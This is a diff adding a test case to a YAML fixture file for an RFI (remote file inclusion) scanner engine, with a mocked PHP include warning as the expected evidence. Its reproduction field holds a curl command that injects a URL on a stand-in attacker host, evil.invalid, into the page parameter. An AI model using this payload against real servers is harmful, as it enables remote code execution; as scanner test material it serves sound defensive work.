@@ -6,6 +6,20 @@ class: RFIEngine
 engine: rfi
 
 cases:
+  - id: rfi_include_wrapper_failed
+    method: check
+    expect: positive
+    url: http://127.0.0.1:8080/index.php?page=local
+    param: page
+    parsed_query: "page=local"
+    normal_resp: [200, "welcome home page", {}]
+    responses:
+      /index.php:
+        status: 500
+        body: "Warning: include(http://evil.invalid/x.php): failed to open stream: Connection refused in /var/www/index.php on line 12"
+    evidence_contains: "failed to open stream"
+    reproduction: "curl --get 'http://127.0.0.1:8080/index.php' --data-urlencode 'page=http://evil.invalid/x.php'  # allow_url_include 生效"
+
   - id: rfi_remote_stream_error
     method: check
     expect: positive
